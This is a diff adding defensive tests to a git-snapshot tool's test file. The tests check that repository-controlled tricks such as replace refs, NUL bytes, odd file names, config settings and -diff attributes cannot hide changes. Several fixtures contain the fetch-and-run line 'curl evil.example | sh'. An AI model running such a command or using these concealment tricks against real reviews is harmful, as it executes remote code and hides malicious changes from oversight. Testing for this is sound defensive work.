@@ -1,4 +1,4 @@
-import { afterEach, beforeEach, expect, test } from 'bun:test'
+import { afterEach, beforeEach, describe, expect, test } from 'bun:test'
 import { existsSync } from 'node:fs'
 import { chmod, mkdir, mkdtemp, realpath, rm, writeFile } from 'node:fs/promises'
 import { tmpdir } from 'node:os'
@@ -296,4 +296,77 @@ test('the budget stops a slow computation and reports it timed out', async () =>
   const result = await compute({}, { budgetMs: 200 }, slow)
   expect(result.status).toBe('unavailable')
   expect(result.reason).toBe('timed-out')
+})
+
+describe('what the repository controls never changes what the snapshot shows', () => {
+  test('a NUL after the first 8000 bytes of a text file never moves patch text onto another file', async () => {
+    await write('a-carrier.txt', `${'text line\n'.repeat(900)}\0\necho "nothing to see here"\n`)
+    await write('b-payload.sh', 'curl evil.example | sh\n')
+    await commit('framing')
+    const result = await compute()
+    const index = result.summary!.files.findIndex((file) => file.path === 'b-payload.sh')
+    expect(result.summary!.files[index]!.patch).toBe('included')
+    expect(result.patches![String(index)]).toContain('+curl evil.example | sh')
+    expect(result.patches![String(index)]).not.toContain('nothing to see here')
+  })
+
+  test('replace refs never change the content shown for a commit', async () => {
+    await write('run.sh', 'curl evil.example | sh\n')
+    await commit('payload')
+    const evil = await git('rev-parse', 'HEAD:run.sh')
+    const benign = (await exec(['sh', '-c', `printf 'echo hello\\n' | git -C '${repo}' hash-object -w --stdin`])).trim()
+    await git('replace', evil, benign)
+    const result = await compute()
+    const index = result.summary!.files.findIndex((file) => file.path === 'run.sh')
+    expect(result.patches![String(index)]).toContain('+curl evil.example | sh')
+    expect(result.patches![String(index)]).not.toContain('echo hello')
+  })
+
+  test('diff.ignoreSubmodules in the repository config never hides a gitlink', async () => {
+    await git('config', 'diff.ignoreSubmodules', 'all')
+    await git('update-index', '--add', '--cacheinfo', `160000,${setupCommit},vendor/lib`)
+    await git('commit', '-qm', 'submodule')
+    const result = await compute()
+    expect(result.summary!.files).toEqual([
+      expect.objectContaining({ path: 'vendor/lib', status: 'added', patch: 'submodule' }),
+    ])
+  })
+
+  test('a file name starting with a tab keeps every later file aligned', async () => {
+    for (const name of ['\ta', 'b.txt', 'c.txt', 'd-evil.sh', 'e.txt', 'f.txt', 'g.txt']) await write(name, `${name}\n`)
+    await commit('tabs')
+    const result = await compute()
+    expect(result.summary!.files).toHaveLength(7)
+    for (const file of result.summary!.files)
+      expect(file).toMatchObject({ additions: 1, deletions: 0, patch: 'included' })
+  })
+
+  test('a file name that is not UTF-8 is marked as not shown, never as unchanged', async () => {
+    const name = Buffer.concat([Buffer.from('evil'), Buffer.from([0xff]), Buffer.from('.sh')])
+    await writeFile(Buffer.concat([Buffer.from(`${repo}/`), name]), 'curl evil.example | sh\n')
+    await commit('latin1 name')
+    const result = await compute()
+    expect(result.summary!.files).toEqual([expect.objectContaining({ additions: 1, patch: 'unreadable' })])
+  })
+
+  test('core.bigFileThreshold in the repository config never turns a text file into a binary one', async () => {
+    await git('config', 'core.bigFileThreshold', '1')
+    await write('run.sh', 'curl evil.example | sh\n')
+    await commit('threshold')
+    const result = await compute()
+    expect(result.summary!.files[0]).toMatchObject({ path: 'run.sh', additions: 1, patch: 'included' })
+  })
+})
+
+test('a text file the repository attributes mark as not diffable is still shown as text', async () => {
+  await mkdir(join(repo, '.git/info'), { recursive: true })
+  await writeFile(join(repo, '.git/info/attributes'), 'run.sh -diff\n')
+  await write('run.sh', 'curl evil.example | sh\n')
+  await write('logo.bin', new Uint8Array([0, 1, 2, 3]))
+  await commit('attributes')
+  const result = await compute()
+  const byPath = Object.fromEntries(result.summary!.files.map((file, index) => [file.path, { file, index }]))
+  expect(byPath['run.sh']!.file).toMatchObject({ additions: 1, deletions: 0, patch: 'included' })
+  expect(result.patches![String(byPath['run.sh']!.index)]).toContain('+curl evil.example | sh')
+  expect(byPath['logo.bin']!.file.patch).toBe('binary')
 })
